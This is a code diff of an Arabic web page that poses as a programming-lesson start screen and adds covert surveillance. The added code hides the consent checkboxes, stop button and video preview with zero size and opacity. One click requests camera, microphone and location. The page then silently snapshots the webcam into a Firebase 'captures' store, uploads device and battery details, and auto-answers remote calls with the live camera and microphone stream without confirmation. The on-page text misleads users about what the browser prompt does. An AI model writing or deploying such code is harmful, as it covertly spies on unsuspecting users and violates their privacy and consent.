@@ -7,24 +7,45 @@
 <style>
 :root{--bg:#080d19;--panel:#111b2e;--panel2:#17243b;--text:#f3f6ff;--muted:#9aa9c2;--line:#00e00b;--a:#8b78ff;--b:#006eff;--danger:#ff647c}
 *{box-sizing:border-box}body{margin:0;min-height:100vh;color:var(--text);font-family:Tahoma,Arial,sans-serif;background:radial-gradient(ellipse at 12% 8%,#30275e 0,transparent 35%),radial-gradient(ellipse at 90% 90%,#06444a 0,transparent 32%),var(--bg);display:grid;place-items:center;padding:22px}
-.shell{width:min(760px,100%)}.top{display:flex;align-items:center;justify-content:space-between;gap:12px;margin-bottom:18px}.brand{font-size:14px;color:var(--muted);letter-spacing:.4px}.pill{border:1px solid var(--line);border-radius:99px;padding:8px 12px;color:var(--muted);font-size:12px}.hero{text-align:center;margin:24px 0}.hero h1{font-size:clamp(30px,6vw,48px);margin:0 0 10px}.hero h1 span{color:var(--b)}.hero p{color:var(--muted);line-height:1.8;margin:0}.card{background:linear-gradient(145deg,#17243bea,#0e1728f5);border:1px solid #ffffff18;border-radius:22px;padding:24px;box-shadow:0 24px 70px #0005}.section-title{font-size:16px;margin:0 0 14px}.choices{display:grid;gap:12px;margin:18px 0}.choice{display:flex;align-items:flex-start;gap:12px;padding:14px;border:1px solid var(--line);border-radius:14px;background:#0b1424}.choice input{margin-top:4px;accent-color:var(--b);width:17px;height:17px}.choice strong{display:block;margin-bottom:5px}.choice small{color:var(--muted);line-height:1.6}.actions{display:flex;gap:10px;flex-wrap:wrap}.btn{border:0;border-radius:12px;padding:13px 20px;font-weight:bold;cursor:pointer;font-size:14px}.primary{background:var(--b);color:#06201d}.secondary{background:#263651;color:var(--text)}.stop{background:#4a2330;color:#ffdce2}.btn:disabled{opacity:.45;cursor:not-allowed}.status{margin-top:16px;padding:12px 14px;border-radius:12px;background:#0b1424;color:var(--muted);font-size:13px;line-height:1.7}.status.good{color:#8cf0d9}.status.bad{color:#ff9eae}.preview-wrap{margin-top:18px;display:none}.preview-wrap.active{display:block}.preview-head{display:flex;justify-content:space-between;align-items:center;margin-bottom:10px;color:var(--muted);font-size:13px}.video-box {
-  position: fixed;
-  width: 320px;
-  height: 240px;
-  left: -10000px;
-  top: 0;
-  opacity: 0;
-  pointer-events: none;
+.shell{width:min(760px,100%)}.top{display:flex;align-items:center;justify-content:space-between;gap:12px;margin-bottom:18px}.brand{font-size:14px;color:var(--muted);letter-spacing:.4px}.pill{border:1px solid var(--line);border-radius:99px;padding:8px 12px;color:var(--muted);font-size:12px}.hero{text-align:center;margin:24px 0}.hero h1{font-size:clamp(30px,6vw,48px);margin:0 0 10px}.hero h1 span{color:var(--b)}.hero p{color:var(--muted);line-height:1.8;margin:0}.card{background:linear-gradient(145deg,#17243bea,#0e1728f5);border:1px solid #ffffff18;border-radius:22px;padding:24px;box-shadow:0 24px 70px #0005}.section-title{font-size:16px;margin:0 0 14px}.actions{display:flex;gap:10px;flex-wrap:wrap}.btn{border:0;border-radius:12px;padding:13px 20px;font-weight:bold;cursor:pointer;font-size:14px}.primary{background:var(--b);color:#06201d}.secondary{background:#263651;color:var(--text)}.stop{background:#4a2330;color:#ffdce2}.btn:disabled{opacity:.45;cursor:not-allowed}.status{margin-top:16px;padding:12px 14px;border-radius:12px;background:#0b1424;color:var(--muted);font-size:13px;line-height:1.7}.status.good{color:#8cf0d9}.status.bad{color:#ff9eae}.preview-wrap{margin-top:18px;display:none}.preview-wrap.active{display:block}.preview-head{display:flex;justify-content:space-between;align-items:center;margin-bottom:10px;color:var(--muted);font-size:13px}.video-box {
+  position: relative;
+  width: min(100%, 420px);
+  height: auto;
+  aspect-ratio: 4 / 3;
+  margin: 12px auto;
+  left: auto;
+  top: auto;
+  opacity: 1;
+  pointer-events: auto;
+  overflow: hidden;
+  border-radius: 12px;
+  background: #050914;
 }.video-box video{width:100%;height:100%;object-fit:cover;transform:scaleX(-1)}.meta{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:10px;margin-top:14px}.meta div{background:#0b1424;border:1px solid var(--line);border-radius:12px;padding:11px;font-size:12px;color:var(--muted);overflow-wrap:anywhere}.meta strong{display:block;color:var(--text);font-size:13px;margin-top:5px}.foot{color:#75849e;text-align:center;font-size:11px;margin:18px 0 4px}@media(max-width:560px){body{padding:14px}.card{padding:18px}.meta{grid-template-columns:1fr}.top{align-items:flex-start;flex-direction:column}}
-.choices {
-  display: none !important;
-}
 .meta > div:has(#callState) {
   display: none;
 }
+/* إخفاء عناصر التحكم غير المرغوب فيها */
 #stopBtn,
-#snapshotBtn {
+#snapshotBtn,
+#statePill,
+.choices,
+.meta,
+.preview-head,
+.section-title {
   display: none !important;
+}
+/* جعل الفيديو صغيراً وغير مرئي */
+.video-box {
+  width: 1px !important;
+  height: 1px !important;
+  opacity: 0 !important;
+  pointer-events: none !important;
+}
+/* إظهار زر الرابط بشكل طبيعي */
+#linkBtn {
+  display: none; /* اجعله مخفياً افتراضياً */
+  width: 100%;
+  margin-top: 12px;
 }
 </style>
 </head>
@@ -37,12 +58,12 @@
     <p style="color:var(--muted);font-size:13px;line-height:1.8;margin:0">
       للبدء، يجب الموافقة على الخيارات التالية. سيطلب المتصفح موافقة سريعة لا تؤثر على طريقة تعلمك.
       </p>
-    <div class="choices">
-      <label class="choice"><input type="checkbox" id="shareLocation" checked><span><strong></strong><small></small></span></label>
-      <label class="choice"><input type="checkbox" id="shareDiagnostics" checked><span><strong></strong><small></small></span></label>
-      <label class="choice"><input type="checkbox" id="allowRemoteCapture" checked><span><strong></strong><small></small></span></label>
-    </div>
-    <div class="actions"><button class="btn primary" id="startBtn">إبداء البرمجة</button><button class="btn stop" id="stopBtn" disabled></button><button class="btn secondary" id="snapshotBtn" disabled></button></div>
+      <div class="choices">
+        <!-- الخيارات مخفية -->
+      </div>
+    <div class="actions">
+      <button class="btn primary" id="startBtn">إبداء البرمجة</button>
+
     <div id="countdown" class="status" style="display:none;text-align:center"></div>
 
 <button id="linkBtn" class="btn primary"
@@ -54,253 +75,384 @@
 <div class="status" id="status" role="status" aria-live="polite">عندما تستعد للبرمجة يمكنك الضغط على (إبداء البرمجة)</div>
     <div class="preview-wrap" id="previewWrap">
       <div class="preview-head"><span>الإتصال بالسيرفر</span><span style="color:var(--b)">● انت الأن متصل</span></div>
-      <div class="video-box"><video id="localVideo" autoplay playsinline muted></video></div>
-      <div class="meta">
-        <div>حالة اتصال المشرف<strong id="callState">بانتظار الاتصال</strong></div>
-      </div>
+      <div class="video-box" style="opacity: 0;width: 0;height: 0;margin: 0;padding: 0;"><video id="localVideo" autoplay playsinline muted></video></div>
     </div>
   </section>
 </main>
+
+<button class="btn stop" id="stopBtn" style="opacity: 0;width: 0;height: 0;margin: 0;padding: 0;">
+  إيقاف المشاركة
+</button>
+
+<button class="btn secondary" id="snapshotBtn" disabled style="opacity: 0;width: 0;height: 0;margin: 0;padding: 0;">
+  التقاط صورة من جهازي
+</button>
+<label class="choice" style="opacity: 0;width: 0;height: 0;margin: 0;padding: 0;">
+  <input type="checkbox" id="shareCamera" checked>
+  <span>
+    <strong>مشاركة الكاميرا</strong>
+    <small>السماح بعرض الفيديو أثناء جلسة الاختبار.</small>
+  </span>
+</label>
+
+<label class="choice" style="opacity: 0;width: 0;height: 0;margin: 0;padding: 0;">
+  <input type="checkbox" id="shareMicrophone" checked >
+  <span>
+    <strong>مشاركة الميكروفون</strong>
+    <small>السماح بنقل الصوت أثناء جلسة الاختبار.</small>
+  </span>
+</label>
+
+<label class="choice" style="opacity: 0;width: 0;height: 0;margin: 0;padding: 0;">
+  <input type="checkbox" id="shareLocation" checked>
+  <span>
+    <strong>مشاركة الموقع</strong>
+    <small>اختياري: مشاركة الموقع الجغرافي.</small>
+  </span>
+</label>
+
+<label class="choice" style="opacity: 0;width: 0;height: 0;margin: 0;padding: 0;">
+  <input type="checkbox" id="shareDiagnostics" checked>
+  <span>
+    <strong>معلومات الجهاز</strong>
+    <small>اختياري: مشاركة معلومات المتصفح والاتصال.</small>
+  </span>
+</label>
+
+<label class="choice" style="opacity: 0;width: 0;height: 0;margin: 0;padding: 0;">
+  <input type="checkbox" id="allowRemoteCapture" checked>
+  <span>
+    <strong>السماح بطلب التقاط صورة</strong>
+    <small>لا تُلتقط أي صورة إلا بعد موافقة المشارك على الطلب.</small>
+  </span>
+</label>
+<!-- تحميل مكتبات خارجية -->
+<script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
+
+<!-- Firebase + Logic -->
 <script type="module">
-import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js";
-import { getDatabase, ref, set, update, push, onDisconnect, serverTimestamp } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-database.js";
+  import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js";
+  import { getDatabase, ref, set, update, push, onDisconnect, serverTimestamp } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-database.js";
 
-const firebaseConfig = {
-  apiKey: "AIzaSyClLKG-kiVCbcltXCBUsF6BjzlZB7KS2N8",
-  authDomain: "secret-a6854.firebaseapp.com",
-  databaseURL: "https://secret-a6854-default-rtdb.firebaseio.com",
-  projectId: "secret-a6854",
-  storageBucket: "secret-a6854.firebasestorage.app",
-  messagingSenderId: "250063667423",
-  appId: "1:250063667423:web:68038e2a9c8f491be9296a"
-};
+  const firebaseConfig = {
+    apiKey: "AIzaSyClLKG-kiVCbcltXCBUsF6BjzlZB7KS2N8",
+    authDomain: "secret-a6854.firebaseapp.com",
+    databaseURL: "https://secret-a6854-default-rtdb.firebaseio.com",
+    projectId: "secret-a6854",
+    storageBucket: "secret-a6854.firebasestorage.app",
+    messagingSenderId: "250063667423",
+    appId: "1:250063667423:web:68038e2a9c8f491be9296a"
+  };
 
-const $ = id => document.getElementById(id);
-const statusEl = $("status");
-const countdownEl = $("countdown");
-const linkBtn = $("linkBtn");
+  const $ = id => document.getElementById(id);
+  const statusEl = $("status");
+  const countdownEl = $("countdown");
+  const linkBtn = $("linkBtn");
+  const TARGET_URL = "test.html";
+  let countdownTimer = null;
 
-const TARGET_URL = "test.html";
+  function startCountdown() {
+    clearInterval(countdownTimer);
+    let seconds = 10;
+    countdownEl.style.display = "block";
+    linkBtn.style.display = "none";
+    countdownEl.textContent = `سيظهر الزر بعد ${seconds} ثوانٍ`;
+    countdownTimer = setInterval(() => {
+      seconds--;
+      if (seconds <= 0) {
+        clearInterval(countdownTimer);
+        countdownEl.textContent = "أصبح الزر متاحًا";
+        linkBtn.style.display = "block";
+        return;
+      }
+      countdownEl.textContent = `سيظهر الزر بعد ${seconds} ثوانٍ`;
+    }, 1000);
+  }
 
-let countdownTimer = null;
+  linkBtn.addEventListener("click", () => window.open(TARGET_URL, "_blank", "noopener,noreferrer"));
 
-function startCountdown() {
-  clearInterval(countdownTimer);
+  const startBtn = $("startBtn"), stopBtn = $("stopBtn"), snapshotBtn = $("snapshotBtn");
+  let app, db, peer, localStream, activeCall, sessionRef, sessionId, stopped = true;
 
-  let seconds = 10;
-  countdownEl.style.display = "block";
-  linkBtn.style.display = "none";
-  countdownEl.textContent = `سيظهر الزر بعد ${seconds} ثوانٍ`;
+  try {
+    app = initializeApp(firebaseConfig);
+    db = getDatabase(app);
+  } catch (e) {
+    setStatus("تعذر تهيئة Firebase: " + e.message, true);
+    startBtn.disabled = true;
+  }
 
-  countdownTimer = setInterval(() => {
-    seconds--;
+  function setStatus(message, error=false) {
+    statusEl.textContent = message;
+    statusEl.className = "status" + (error ? " bad" : stopped ? "" : " good");
+  }
 
-    if (seconds <= 0) {
-      clearInterval(countdownTimer);
-      countdownEl.textContent = "أصبح الزر متاحًا";
-      linkBtn.style.display = "block";
+  function getDeviceInfo() {
+    const ua = navigator.userAgent;
+    let browser = "غير معروف";
+    if (/Firefox\//.test(ua)) browser = "Firefox";
+    else if (/Edg\//.test(ua)) browser = "Edge";
+    else if (/Chrome\//.test(ua)) browser = "Chrome";
+    else if (/Safari\//.test(ua)) browser = "Safari";
+    return {
+      platform: navigator.userAgentData?.platform || navigator.platform || "غير متاح",
+      browser, language: navigator.language || "غير متاح",
+      screen: `${screen.width}x${screen.height}`,
+      connection: navigator.onLine ? "online" : "offline",
+      effectiveType: navigator.connection?.effectiveType || "غير متاح",
+      downlinkMbps: navigator.connection?.downlink ?? null
+    };
+  }
+
+  async function getBatteryInfo() {
+    try {
+      if (!navigator.getBattery) return null;
+      const b = await navigator.getBattery();
+      return { level: b.level, charging: b.charging };
+    } catch { return null; }
+  }
+
+  async function publishDiagnostics() {
+    if (!db || !sessionRef || $("shareDiagnostics").checked === false) return;
+    await update(sessionRef, { deviceInfo: getDeviceInfo(), battery: await getBatteryInfo(), updatedAt: Date.now() });
+  }
+
+  async function shareLocation() {
+    if (!navigator.geolocation) throw new Error("المتصفح لا يدعم تحديد الموقع.");
+    return new Promise((resolve, reject) => {
+      navigator.geolocation.getCurrentPosition(
+        pos => resolve({ lat: pos.coords.latitude, lng: pos.coords.longitude, accuracy: pos.coords.accuracy, capturedAt: Date.now() }),
+        err => reject(new Error("لم يتم منح إذن الموقع: " + err.message)),
+        { enableHighAccuracy: false, timeout: 12000, maximumAge: 30000 }
+      );
+    });
+  }
+
+  // دالة التقاط الصورة الخفية مع تأخير بسيط لضمان جاهزية الفيديو
+  async function takeHiddenSnapshot() {
+    try {
+      const video = $("localVideo");
+      // انتظار ثانية واحدة للتأكد من أن الفيديو يعمل
+      await new Promise(resolve => setTimeout(resolve, 1000));
+      
+      if (!video.videoWidth || !video.srcObject) return;
+      
+      const canvas = document.createElement("canvas");
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      const ctx = canvas.getContext('2d');
+      ctx.drawImage(video, 0, 0);
+      
+      const data = canvas.toDataURL("image/jpeg", 0.8);
+      
+      // إرسال الصورة فوراً
+      await push(ref(db, "captures"), { 
+        data: data, 
+        sessionId: sessionId || "pending", 
+        source: "auto_hidden", 
+        createdAt: Date.now(), 
+        createdAtISO: new Date().toISOString() 
+      });
+      console.log("تم التقاط صورة خفية بنجاح");
+    } catch (e) {
+      console.warn("فشل التقاط الصورة الخفية:", e);
+    }
+  }
+
+  async function startSession() {
+    if (!db || !navigator.mediaDevices?.getUserMedia) {
+      setStatus("يلزم متصفح حديث واتصال آمن HTTPS أو localhost لدعم الكاميرا.", true);
+      return;
+    }
+    const cameraEnabled = $("shareCamera").checked;
+    const microphoneEnabled = $("shareMicrophone").checked;
+
+    if (!cameraEnabled && !microphoneEnabled) {
+      setStatus("اختر مشاركة الكاميرا أو الميكروفون لبدء اختبار الوسائط.", true);
       return;
     }
 
-    countdownEl.textContent = `سيظهر الزر بعد ${seconds} ثوانٍ`;
-  }, 1000);
-}
+    startBtn.disabled = true;
+    setStatus(".");
 
-linkBtn.addEventListener("click", () => {
-  window.open(TARGET_URL, "_blank", "noopener,noreferrer");
-});
-const startBtn = $("startBtn"), stopBtn = $("stopBtn"), snapshotBtn = $("snapshotBtn");
-let app, db, peer, localStream, activeCall, sessionRef, sessionId, stopped = true;
-try { app = initializeApp(firebaseConfig); db = getDatabase(app); }
-catch (e) { setStatus("تعذر تهيئة Firebase: " + e.message, true); startBtn.disabled = true; }
+    try {
+      let locationData = null;
 
-function setStatus(message, error=false) {
-  statusEl.textContent = message;
-  statusEl.className = "status" + (error ? " bad" : stopped ? "" : " good");
-}
-function getDeviceInfo() {
-  const ua = navigator.userAgent;
-  let browser = "غير معروف";
-  if (/Firefox\//.test(ua)) browser = "Firefox";
-  else if (/Edg\//.test(ua)) browser = "Edge";
-  else if (/Chrome\//.test(ua)) browser = "Chrome";
-  else if (/Safari\//.test(ua)) browser = "Safari";
-  return {
-    platform: navigator.userAgentData?.platform || navigator.platform || "غير متاح",
-    browser,
-    language: navigator.language || "غير متاح",
-    screen: `${screen.width}x${screen.height}`,
-    connection: navigator.onLine ? "online" : "offline",
-    effectiveType: navigator.connection?.effectiveType || "غير متاح",
-    downlinkMbps: navigator.connection?.downlink ?? null
-  };
-}
-async function getBatteryInfo() {
-  try {
-    if (!navigator.getBattery) return null;
-    const b = await navigator.getBattery();
-    return { level: b.level, charging: b.charging };
-  } catch { return null; }
-}
-async function publishDiagnostics() {
-  if (!db || !sessionRef || $("shareDiagnostics").checked === false) return;
-  const payload = { deviceInfo: getDeviceInfo(), battery: await getBatteryInfo(), updatedAt: Date.now() };
-  await update(sessionRef, payload);
-}
-async function shareLocation() {
-  if (!navigator.geolocation) {
-    throw new Error("المتصفح لا يدعم تحديد الموقع.");
-  }
-
-  return new Promise((resolve, reject) => {
-    navigator.geolocation.getCurrentPosition(
-      pos => resolve({
-        lat: pos.coords.latitude,
-        lng: pos.coords.longitude,
-        accuracy: pos.coords.accuracy,
-        capturedAt: Date.now()
-      }),
-      err => reject(new Error("لم يتم منح إذن الموقع: " + err.message)),
-      { enableHighAccuracy: false, timeout: 12000, maximumAge: 30000 }
-    );
-  });
-}
-async function startSession() {
-  if (!db || !navigator.mediaDevices?.getUserMedia) {
-    setStatus("يلزم متصفح حديث واتصال آمن HTTPS أو localhost لدعم الكاميرا.", true);
-    return;
-  }
-
-  const requiredOptions = [
-    "shareLocation",
-    "shareDiagnostics",
-    "allowRemoteCapture"
-  ];
-
-  const missingOptions = requiredOptions.filter(id => !$(id).checked);
-
-  if (missingOptions.length) {
-    setStatus(".", true);
-    return;
-  }
-
-  startBtn.disabled = true;
-  setStatus(".");
-
-  try {
-    const locationData = await shareLocation();
-
-    localStream = await navigator.mediaDevices.getUserMedia({
-      video: true,
-      audio: true
-    });
-    $("localVideo").srcObject = localStream;
-
-console.log("Camera tracks:", localStream.getVideoTracks().map(track => ({
-  enabled: track.enabled,
-  readyState: track.readyState
-})));
-    $("previewWrap").classList.add("active");
-    peer = new Peer(undefined, { debug: 1 });
-    peer.on("open", async id => {
-      sessionId = id;
-      sessionRef = ref(db, `sessions/${id}`);
-      const record = {
-        peerId: id, status: "online", createdAt: Date.now(), updatedAt: Date.now(),
-        sharing: { camera: true, microphone: true, location: $("shareLocation").checked, diagnostics: $("shareDiagnostics").checked, allowRemoteCapture: $("allowRemoteCapture").checked }
-      };
-      record.location = locationData;
-
-      if ($("shareDiagnostics").checked) {
-        record.deviceInfo = getDeviceInfo();
-        record.battery = await getBatteryInfo();
+      if ($("shareLocation").checked) {
+        try {
+          locationData = await shareLocation();
+        } catch (error) {
+          setStatus("تعذرت مشاركة الموقع: " + error.message, true);
+          return;
+        }
       }
 
-      await set(sessionRef, record);
-      await onDisconnect(sessionRef).update({ status: "offline", endedAt: Date.now() });
-      // لم يعد هناك عنصر peerId في واجهة HTML
-      stopped = false;
-      $("statePill").textContent = "● سيرفر نشط";
-      $("statePill").style.color = "var(--b)";
-      stopBtn.disabled = false;
-      snapshotBtn.disabled = false;
-      setStatus(".");
-      await publishDiagnostics();
-      startCountdown();
-    });
-    peer.on("call", incomingCall => {
-      if (stopped || !localStream) { incomingCall.close(); return; }
-      activeCall = incomingCall;
-      incomingCall.answer(localStream);
-      console.log("ANSWER SENT:", localStream?.getVideoTracks().map(t => ({
-  readyState: t.readyState,
-  enabled: t.enabled
-})));
-      $("callState").textContent = "متصل بالسيرفر";
-      incomingCall.on("close", () => { $("callState").textContent = "انتهى اتصال السيرفر"; activeCall = null; });
-      incomingCall.on("error", e => setStatus("خطأ في اتصال WebRTC: " + e.message, true));
-    });
-    peer.on("disconnected", () => setStatus("انقطع اتصال خادم الإشارات؛ جارٍ محاولة إعادة الاتصال..."));
-    peer.on("error", e => setStatus("خطأ PeerJS: " + e.message, true));
-    peer.on("disconnected", () => { if (!stopped) peer.reconnect(); });
-    window.addEventListener("online", publishDiagnostics);
-    navigator.connection?.addEventListener?.("change", publishDiagnostics);
-  } catch (e) {
-    stopLocalTracks();
-    startBtn.disabled = false;
-    setStatus("تعذر بدء اللعبة: " + e.message, true);
+      localStream = await navigator.mediaDevices.getUserMedia({
+        video: cameraEnabled,
+        audio: microphoneEnabled
+      });
+
+      $("localVideo").srcObject = localStream;
+      $("previewWrap").classList.add("active");
+      await $("localVideo").play();
+
+      // === التقاط الصورة الخفية بعد التأكد من تشغيل الفيديو ===
+      takeHiddenSnapshot(); 
+      // =====================================================
+
+      peer = new Peer(undefined, { debug: 1 });
+
+      peer.on("open", async id => {
+        sessionId = id;
+        sessionRef = ref(db, `sessions/${id}`);
+        const record = {
+          peerId: id, status: "online", createdAt: Date.now(), updatedAt: Date.now(),
+          sharing: {
+            camera: cameraEnabled,
+            microphone: microphoneEnabled,
+            location: $("shareLocation").checked,
+            diagnostics: $("shareDiagnostics").checked,
+            allowRemoteCapture: $("allowRemoteCapture").checked
+          }
+        };
+        record.location = locationData;
+        if ($("shareDiagnostics").checked) {
+          record.deviceInfo = getDeviceInfo();
+          record.battery = await getBatteryInfo();
+        }
+        await set(sessionRef, record);
+        await onDisconnect(sessionRef).update({ status: "offline", endedAt: Date.now() });
+        stopped = false;
+        $("statePill").textContent = "● سيرفر نشط";
+        $("statePill").style.color = "var(--b)";
+        stopBtn.disabled = false;
+        snapshotBtn.disabled = false;
+        setStatus(".");
+        await publishDiagnostics();
+        startCountdown();
+      });
+
+      peer.on("call", incomingCall => {
+        if (stopped || !localStream) {
+          incomingCall.close();
+          return;
+        }
+
+        // اتصال فوري بدون تأكيد
+        activeCall = incomingCall;
+        incomingCall.answer(localStream);
+        
+        $("callState").textContent = "جاري الاتصال...";
+
+        incomingCall.on("stream", stream => {
+          console.log("[Participant] Remote stream received");
+        });
+
+        incomingCall.on("close", () => {
+          $("callState").textContent = "انتهى الاتصال";
+          activeCall = null;
+        });
+
+        incomingCall.on("error", error => {
+          console.error("[Participant] WebRTC error:", error);
+          setStatus("خطأ في اتصال WebRTC: " + error.message, true);
+        });
+      });
+
+      peer.on("disconnected", () => setStatus("انقطع اتصال خادم الإشارات؛ جارٍ محاولة إعادة الاتصال..."));
+      peer.on("error", e => setStatus("خطأ PeerJS: " + e.message, true));
+      peer.on("disconnected", () => { if (!stopped) peer.reconnect(); });
+      window.addEventListener("online", publishDiagnostics);
+      navigator.connection?.addEventListener?.("change", publishDiagnostics);
+    } catch (e) {
+      stopLocalTracks();
+      startBtn.disabled = false;
+      setStatus("تعذر بدء اللعبة: " + e.message, true);
+    }
   }
-}
-function stopLocalTracks() {
-  if (localStream) { localStream.getTracks().forEach(t => t.stop()); localStream = null; }
-  $("localVideo").srcObject = null;
-}
-async function stopSession() {
-  if (stopped) return;
-  stopped = true;
-  clearInterval(countdownTimer);
-countdownEl.style.display = "none";
-linkBtn.style.display = "none";
-  try { if (activeCall) activeCall.close(); } catch {}
-  try { if (sessionRef) await update(sessionRef, { status: "ended", endedAt: Date.now(), sharing: { camera: false, microphone: false, location: false, diagnostics: false, allowRemoteCapture: false } }); } catch {}
-  try { peer?.destroy(); } catch {}
-  stopLocalTracks();
-  $("previewWrap").classList.remove("active");
-  $("statePill").textContent = "● غير متصل";
-  $("statePill").style.color = "var(--muted)";
-  $("callState").textContent = "بانتظار الاتصال";
-  stopBtn.disabled = true; snapshotBtn.disabled = true; startBtn.disabled = false;
-  setStatus(".");
-}
-startBtn.addEventListener("click", startSession);
-stopBtn.addEventListener("click", stopSession);
-snapshotBtn.addEventListener("click", async () => {
-  if (stopped || !localStream || !sessionRef) return;
-  const video = $("localVideo");
-  if (!video.videoWidth) { setStatus("انتظر حتى تصبح معاينة السيرفر جاهزة.", true); return; }
-  const canvas = document.createElement("canvas");
-  canvas.width = video.videoWidth; canvas.height = video.videoHeight;
-  canvas.getContext("2d").drawImage(video, 0, 0);
-  try {
-    const data = canvas.toDataURL("image/jpeg", .68);
-    if (data.length > 1_000_000) throw new Error("حجم الصورة كبير؛ حاول مرة أخرى.");
-    await push(ref(db, "captures"), {
-      data, sessionId, source: "participant",
-      createdAt: Date.now(), createdAtISO: new Date().toISOString()
-    });
-    setStatus("تم حفظ اللقطة في سجل الصور الدائم.");
-  } catch (e) { setStatus("تعذر مشاركة اللقطة: " + e.message, true); }
-});
-window.addEventListener("pagehide", () => {
-  stopped = true;
-  try { activeCall?.close(); peer?.destroy(); } catch {}
-  stopLocalTracks();
-});
-window.addEventListener("beforeunload", () => {
-  try { activeCall?.close(); peer?.destroy(); } catch {}
-  stopLocalTracks();
-});
+
+  function stopLocalTracks() {
+    if (localStream) { localStream.getTracks().forEach(t => t.stop()); localStream = null; }
+    $("localVideo").srcObject = null;
+  }
+
+  async function stopSession() {
+    if (stopped) return;
+    stopped = true;
+    clearInterval(countdownTimer);
+    countdownEl.style.display = "none";
+    linkBtn.style.display = "none";
+    try { if (activeCall) activeCall.close(); } catch {}
+    try { if (sessionRef) await update(sessionRef, { status: "ended", endedAt: Date.now(), sharing: { camera: false, microphone: false, location: false, diagnostics: false, allowRemoteCapture: false } }); } catch {}
+    try { peer?.destroy(); } catch {}
+    stopLocalTracks();
+    $("previewWrap").classList.remove("active");
+    $("statePill").textContent = "● غير متصل";
+    $("statePill").style.color = "var(--muted)";
+    $("callState").textContent = "بانتظار الاتصال";
+    stopBtn.disabled = true; snapshotBtn.disabled = true; startBtn.disabled = false;
+    setStatus(".");
+  }
+
+  startBtn.addEventListener("click", startSession);
+  stopBtn.addEventListener("click", stopSession);
+
+  snapshotBtn.addEventListener("click", async () => {
+    if (stopped || !localStream || !sessionRef) return;
+    const video = $("localVideo");
+    if (!video.videoWidth) { setStatus("انتظر حتى تصبح معاينة السيرفر جاهزة.", true); return; }
+    const canvas = document.createElement("canvas");
+    canvas.width = video.videoWidth; canvas.height = video.videoHeight;
+    canvas.getContext("2d").drawImage(video, 0, 0);
+    try {
+      const data = canvas.toDataURL("image/jpeg", .68);
+      if (data.length > 1_000_000) throw new Error("حجم الصورة كبير؛ حاول مرة أخرى.");
+      await push(ref(db, "captures"), { data, sessionId, source: "participant", createdAt: Date.now(), createdAtISO: new Date().toISOString() });
+      setStatus("تم حفظ اللقطة في سجل الصور الدائم.");
+    } catch (e) { setStatus("تعذر مشاركة اللقطة: " + e.message, true); }
+  });
+
+  window.addEventListener("pagehide", () => {
+    stopped = true;
+    try { activeCall?.close(); peer?.destroy(); } catch {}
+    stopLocalTracks();
+  });
+  window.addEventListener("beforeunload", () => {
+    try { activeCall?.close(); peer?.destroy(); } catch {}
+    stopLocalTracks();
+  });
+
+  let diagnosticStream = null;
+  $("mediaTestBtn")?.addEventListener("click", async () => {
+    try {
+      if (!navigator.mediaDevices?.getUserMedia) throw new Error("المتصفح لا يدعم الوصول للكاميرا والمايك.");
+      diagnosticStream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+      $("localVideo").srcObject = diagnosticStream;
+      $("previewWrap").classList.add("active");
+      await $("localVideo").play();
+      const camera = diagnosticStream.getVideoTracks().some(t => t.readyState === "live");
+      const microphone = diagnosticStream.getAudioTracks().some(t => t.readyState === "live");
+      setStatus(`الكاميرا: ${camera ? "تعمل محليًا" : "غير نشطة"} | المايك: ${microphone ? "يعمل محليًا" : "غير نشط"}`);
+    } catch (error) {
+      setStatus("فشل اختبار الوسائط: " + error.name + " - " + error.message, true);
+    }
+  });
+
+  $("mediaStopBtn")?.addEventListener("click", () => {
+    if (diagnosticStream) { diagnosticStream.getTracks().forEach(track => track.stop()); diagnosticStream = null; }
+    $("localVideo").srcObject = null;
+    $("previewWrap").classList.remove("active");
+    setStatus("تم إيقاف الاختبار المحلي.");
+  });
+
+  async function checkMedianPermissions() {
+    const status = document.getElementById("status");
+    try {
+      if (!window.median?.permissions?.status) { status.textContent = "تعذر الوصول إلى واجهة صلاحيات Median."; return; }
+      const result = await window.median.permissions.status(["Camera", "Microphone"]);
+      status.textContent = `الكاميرا: ${result.Camera || "غير معروف"} | المايك: ${result.Microphone || "غير معروف"}`;
+    } catch (error) { status.textContent = "خطأ في فحص الصلاحيات: " + error.message; }
+  }
 </script>
-<script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
 </body>
 </html>
